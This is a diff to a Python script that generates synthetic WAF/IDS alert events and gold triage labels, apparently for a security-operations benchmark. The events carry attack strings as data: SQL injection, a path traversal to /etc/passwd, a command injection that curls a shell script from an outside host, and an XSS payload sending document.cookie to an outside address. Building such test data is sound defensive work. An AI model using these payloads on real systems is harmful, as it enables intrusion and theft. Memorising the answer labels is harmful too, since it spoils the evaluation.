@@ -76,7 +76,37 @@ test = [
 test_labels = {"T01":("ask_approval","NEW_ATTACK","approve"),"T02":("silent","ALREADY_BLOCKED",None),"T03":("silent","BENIGN",None),
  "T04":("silent","NOT_MINE",None),"T05":("notify","BLOCKED_BY_DEVICE",None),"T06":("silent","KNOWN_FP",None),
  "T07":("ask_approval","ESCALATION","approve"),"T08":("notify","UNVERIFIED_INSTRUCTION",None)}
-for name, evs, lab in (("dev",dev,dev_labels),("test",test,test_labels)):
+# ---- 관계로 이어 봐야 하는 이벤트 (출발지, 대상 자산, 공격 단계) ----
+def many(prefix, n, t0, cust, rule, ips, uri, st_each):
+    out = []
+    for k, (ip, ts, st) in enumerate(zip(ips, t0, st_each), 1):
+        out.append(ev(f"{prefix}{n+k-1:02d}", ts, cust, "WAF", rule, ip, uri, st, [L(ip, "GET", uri, 200 if st.get("200") else 403)]))
+    return out
+login = "/api/login?id=' OR '1'='1"
+rel = [
+ ev("R01","2026-12-16T09:00","한빛쇼핑","IDS","PORT_SCAN","203.0.113.70","-",{"drop":500},["203.0.113.70 SYN scan 500 ports DROP"]),
+ ev("R02","2026-12-16T09:25","한빛쇼핑","WAF","SQL_INJECTION","203.0.113.70","/checkout?order=1 UNION SELECT card FROM orders--",{"200":4,"403":10},
+    [L("203.0.113.70","GET","/checkout?order=1 UNION SELECT card FROM orders--",200,"sqlmap/1.8")]),
+ *many("R", 3, ["2026-12-16T10:00","2026-12-16T10:08","2026-12-16T10:15","2026-12-16T10:20","2026-12-16T10:40"], "누리통신", "SQL_INJECTION",
+       ["203.0.113.81","203.0.113.82","203.0.113.83","203.0.113.84","203.0.113.85"], login,
+       [{"403":30},{"403":25},{"403":40},{"403":22},{"200":3,"403":20}]),
+ ev("R08","2026-12-16T11:00","한빛쇼핑","WAF","PATH_TRAVERSAL","203.0.113.90","/search?q=../../etc/passwd",{"403":2},
+    [L("203.0.113.90","GET","/search?q=../../etc/passwd",403,"curl/8.5")]),
+]
+rel_labels = {"R01":("notify","BLOCKED_BY_DEVICE",None),"R02":("ask_approval","ESCALATION","approve"),
+ "R03":("notify","BLOCKED_BY_DEVICE",None),"R04":("silent","SAME_CAMPAIGN",None),"R05":("notify","DISTRIBUTED",None),
+ "R06":("silent","SAME_CAMPAIGN",None),"R07":("ask_approval","NEW_ATTACK","pending"),"R08":("notify","BLOCKED_BY_DEVICE",None)}
+xss = "/admin/login?next=<script>fetch('http://203.0.113.181/'+document.cookie)</script>"
+rel_test = [
+ ev("Q01","2026-12-17T09:00","누리통신","IDS","PORT_SCAN","203.0.113.171","-",{"drop":420},["203.0.113.171 SYN scan 420 ports DROP"]),
+ ev("Q02","2026-12-17T09:30","누리통신","WAF","CMD_INJECTION","203.0.113.171","/pay/callback?x=1;curl http://203.0.113.171/a.sh",{"200":1},
+    [L("203.0.113.171","GET","/pay/callback?x=1;curl http://203.0.113.171/a.sh",200,"python-requests")]),
+ *many("Q", 3, ["2026-12-17T10:00","2026-12-17T10:10","2026-12-17T10:15"], "한빛쇼핑", "XSS",
+       ["203.0.113.181","203.0.113.182","203.0.113.183"], xss, [{"403":8},{"403":6},{"403":11}]),
+]
+rel_test_labels = {"Q01":("notify","BLOCKED_BY_DEVICE",None),"Q02":("ask_approval","ESCALATION","approve"),
+ "Q03":("notify","BLOCKED_BY_DEVICE",None),"Q04":("silent","SAME_CAMPAIGN",None),"Q05":("notify","DISTRIBUTED",None)}
+for name, evs, lab in (("dev",dev,dev_labels),("test",test,test_labels),("rel",rel,rel_labels),("rel_test",rel_test,rel_test_labels)):
     w(f"events/{name}.json", evs)
     w(f"events/{name}_labels.json", {k:{"action":a,"reason_code":r,"human":h} for k,(a,r,h) in lab.items()})
-print(len(dev), len(test))
+print(len(dev), len(test), len(rel), len(rel_test))
